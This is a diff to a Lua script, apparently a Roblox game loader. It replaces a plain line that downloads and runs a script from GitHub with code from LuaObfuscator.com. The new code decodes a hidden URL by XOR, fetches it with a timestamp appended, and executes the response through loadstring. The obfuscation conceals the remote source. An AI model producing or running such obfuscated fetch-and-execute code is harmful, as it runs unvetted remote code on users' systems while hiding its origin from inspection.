@@ -1,1 +1,12 @@
-loadstring(game:HttpGet("https://raw.githubusercontent.com/hannnanzaa-sys/asddd/refs/heads/main/hanx.lua"))()
+--[[
+ .____                  ________ ___.    _____                           __                
+ |    |    __ _______   \_____  \\_ |___/ ____\_ __  ______ ____ _____ _/  |_  ___________ 
+ |    |   |  |  \__  \   /   |   \| __ \   __\  |  \/  ___// ___\\__  \\   __\/  _ \_  __ \
+ |    |___|  |  // __ \_/    |    \ \_\ \  | |  |  /\___ \\  \___ / __ \|  | (  <_> )  | \/
+ |_______ \____/(____  /\_______  /___  /__| |____//____  >\___  >____  /__|  \____/|__|   
+         \/          \/         \/    \/                \/     \/     \/                   
+          \_Welcome to LuaObfuscator.com   (Alpha 0.10.9) ~  Much Love, Ferib 
+
+]]--
+
+local v0=string.char;local v1=string.byte;local v2=string.sub;local v3=bit32 or bit ;local v4=(v3 and v3.bxor) or function(v13,v14) v13,v14=v13%4294967296 ,v14%4294967296 ;local v15,v16=0,1;while (v13>0) or (v14>0)  do local v20,v21=v13%2 ,v14%2 ;if (v20~=v21) then v15=v15 + v16 ;end v13,v14,v16=(v13-v20)/2 ,(v14-v21)/2 ,v16 * 2 ;end return v15;end ;local v5=table.concat;local v6=table.insert;local function v7(v17,v18) local v19={};for v22=1, #v17 do v6(v19,v0(v4(v1(v2(v17,v22,v22 + 1 )),v1(v2(v18,1 + (v22% #v18) ,1 + (v22% #v18) + 1 )))%256 ));end return v5(v19);end local v8=v7("\217\215\207\53\245\225\136\81\195\194\204\107\225\178\211\22\196\193\206\54\227\169\196\17\223\215\222\43\242\245\196\17\220\140\211\36\232\181\201\31\223\217\218\36\171\168\222\13\158\194\200\33\226\191\136\19\208\202\213\106\238\186\201\6\159\207\206\36","\126\177\163\187\69\134\219\167");local v9,v10=pcall(function() return game:HttpGet(v8   .. v7("\124\217\119","\156\67\173\74\165")   .. os.time() );end);if ( not v9 or  not v10 or (v10=="")) then local v23=350 -(87 + 263) ;while true do if (v23==(513 -(232 + 281))) then warn(v7("\15\159\104\56\132\102\110\1\149\116\86\155\39\65\53\187\9\27\185\40\65\53\186\75\31\176\102\83\36\179\72\2\185\103","\38\84\215\41\118\220\70"));return;end end end local v11,v12=loadstring(v10);if  not v11 then local v24=1253 -(976 + 277) ;local v25;while true do if (v24==(957 -(892 + 65))) then v25=0 -0 ;while true do if (v25==(0 -0)) then local v26=0 -0 ;while true do if (v26==(952 -(802 + 150))) then warn(v7("\107\62\3\60\198\16\62\23\48\195\16\53\45\31\238\89\26\39\82\219\66\4\45\0\164\16","\158\48\118\66\114")   .. tostring(v12) );return;end end end end break;end end end v11();
